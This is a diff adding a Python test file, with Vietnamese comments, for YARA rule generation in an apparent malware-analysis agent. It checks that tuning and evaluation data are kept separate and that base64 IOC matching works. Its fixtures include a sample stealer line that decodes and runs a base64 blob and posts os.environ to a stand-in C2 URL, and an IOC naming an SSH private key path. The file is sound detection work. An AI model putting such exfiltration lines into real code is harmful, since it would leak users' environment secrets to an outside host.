@@ -1,0 +1,116 @@
+"""Test luật YARA dựng sau báo cáo: tách bộ chỉnh / bộ chấm, chuỗi base64, meta, so với luật chỉ có IOC."""
+
+from __future__ import annotations
+
+import base64
+import json
+from pathlib import Path
+
+import pytest
+
+from agent.yara_post import build_rule, run_post_yara
+from eval.metrics import _yara_compare
+from tools.registry import Registry, ToolResult, tool_config_from
+
+URL = "http://beacon.c2-test.xyz/c"
+CODE = f"exec(base64.b64decode(blob)); requests.post('{URL}', data=dict(os.environ))\n"
+
+
+def _report(**kw):
+    return {"package": {"name": "x", "version": "1", "sha256": "ab" * 32},
+            "family": {"name": "ho_a", "behavior_type": "stealer"}, "iocs": [{"type": "url", "value": URL}],
+            "behaviors": [{"evidence": {"tool": "semgrep_scan", "file": "x.py", "line": 1}}], **kw}
+
+
+class FakeReg:
+    """Bộ tune bắt luật mức 1 báo nhầm nên phải siết; bộ eval trả số khác hẳn."""
+
+    def __init__(self, tune: bool = True):
+        self.calls, self.tune = [], tune
+
+    def call(self, name, inp):
+        self.calls.append(inp)
+        if inp.get("dataset") == "tune":
+            strict = "and 2 of ($api*)" in inp["rule"]
+            return ToolResult(True, {"dataset": "tune" if self.tune else "eval", "tpr": 1.0, "fpr": 0.0 if strict else 0.2,
+                                     "meets_target": strict}, 1)
+        return ToolResult(True, {"dataset": "eval", "tpr": 0.5, "fpr": 0.0, "tpr_other": 0.0, "meets_target": False}, 1)
+
+
+def _pkg(root: Path, text: str = CODE) -> Path:
+    root.mkdir(parents=True)
+    (root / "x.py").write_text(text, encoding="utf-8")
+    return root
+
+
+def test_reported_numbers_come_from_eval_and_are_not_tuned_on(tmp_path):
+    reg, r = FakeReg(), _report()
+    st = run_post_yara(reg, r, _pkg(tmp_path / "p"))
+    assert st["levels"] == [1, 0] and st["tuned_on"] == "tune" and st["tune"] == {"tpr": 1.0, "fpr": 0.0}
+    assert r["yara_test"] == {"tpr": 0.5, "fpr": 0.0} and not st["meets_target"]
+    # 2 lần chỉnh, 1 lần chấm luật cuối, 1 lần chấm luật chỉ IOC; không chỉnh tiếp dù số eval thấp.
+    assert [c.get("dataset") for c in reg.calls] == ["tune", "tune", None, None]
+    assert reg.calls[2]["rule"] == r["yara_rule"] and "$code" not in reg.calls[3]["rule"]
+    assert all(c["family"] == "ho_a" and c["behavior"] == "stealer" for c in reg.calls)
+
+
+def test_without_tune_set_says_so(tmp_path):
+    st = run_post_yara(FakeReg(tune=False), _report(), _pkg(tmp_path / "p"))
+    assert st["tuned_on"] == "eval" and "lạc quan" in st["warning"]
+
+
+def test_meta_and_base64_only_for_network_iocs():
+    r = _report(iocs=[{"value": URL}, {"value": "/home/user/.ssh/id_rsa"}])
+    rule = build_rule(r)
+    assert all(f"{k} = " in rule for k in ("description", "author", "date", "hash")) and "ab" * 32 in rule
+    assert '$ioc0_b64 = "' + URL + '" base64' in rule and "$ioc1_b64" not in rule
+
+
+def test_real_yara_matches_encoded_ioc():
+    yara = pytest.importorskip("yara")
+    rules = yara.compile(source=build_rule(_report(), ioc_only=True), includes=False)
+    for prefix in (b"", b"a", b"ab"):        # lệch 0, 1, 2 byte trong khối base64
+        enc = base64.b64encode(prefix + URL.encode() + b"')")
+        assert rules.match(data=b"exec(b64decode('" + enc + b"'))")
+    assert rules.match(data=URL.upper().encode()) and not rules.match(data=b"http://example.org/")
+
+
+def test_real_yara_all_levels_compile(tmp_path):
+    yara = pytest.importorskip("yara")
+    root = _pkg(tmp_path / "p", "exec(\"dữ liệu\\x41\")\t; requests.post(u, os.environ)\n")
+    for level in range(3):
+        rule = build_rule(_report(), root, level=level)
+        assert yara.compile(source=rule, includes=False).match(data=(root / "x.py").read_bytes() + URL.encode()), rule
+
+
+def test_real_tool_uses_separate_sets(tmp_path):
+    pytest.importorskip("yara")
+    d = tmp_path / "data"
+    variant = CODE.replace(URL, "http://other.c2-test.xyz/z")
+    for sset, texts in {"malicious": {"src": CODE, "bt": variant}, "benign": {"ok": "print(1)\n"},
+                        "train/malicious": {"t1": variant}, "train/benign": {"ok2": "print(2)\n"}}.items():
+        for n, t in texts.items():
+            _pkg(d / sset / n, t)
+    for gt, names in {"ground_truth": ("src", "bt"), "train/ground_truth": ("t1",)}.items():
+        (d / gt).mkdir(parents=True)
+        for n in names:
+            (d / gt / f"{n}.json").write_text(json.dumps({"family": {"name": "ho_a", "behavior_type": "stealer"}}), encoding="utf-8")
+    cfg = {"tools": {"yara": {"malicious_dir": str(d / "malicious"), "benign_dir": str(d / "benign"),
+                              "tune_malicious_dir": str(d / "train/malicious"), "tune_benign_dir": str(d / "train/benign"),
+                              "tune_ground_truth": str(d / "train/ground_truth")}},
+           "paths": {"ground_truth": str(d / "ground_truth")}}
+    root = d / "malicious" / "src"
+    reg = Registry(root, tool_config={"yara_generate_test": tool_config_from(cfg)["yara_generate_test"]})
+    r = _report()
+    st = run_post_yara(reg, r, root)
+    assert st["tuned_on"] == "tune" and st["family_filter"] == "ho_a"
+    assert r["yara_test"] == {"tpr": 1.0, "fpr": 0.0} and st["tpr_other"] == 1.0 and st["other_total"] == 1
+    # Biến thể đổi URL: luật chỉ có IOC chỉ bắt được chính mẫu nguồn.
+    assert st["ioc_only"] == {"tpr": 0.5, "fpr": 0.0, "tpr_other": 0.0}
+
+
+def test_compare_uses_same_reports():
+    rows = [{"tpr": 1.0, "fpr": 0.0, "tpr_other": 1.0, "ioc_only": {"tpr": 0.5, "fpr": 0.0, "tpr_other": 0.0}},
+            {"tpr": 0.0, "fpr": 0.0, "tpr_other": None, "ioc_only": {}}]
+    c = _yara_compare(rows)
+    assert c["full"]["tpr"] == {"mean": 1.0, "n": 1} and c["ioc_only"]["tpr_other"]["mean"] == 0.0
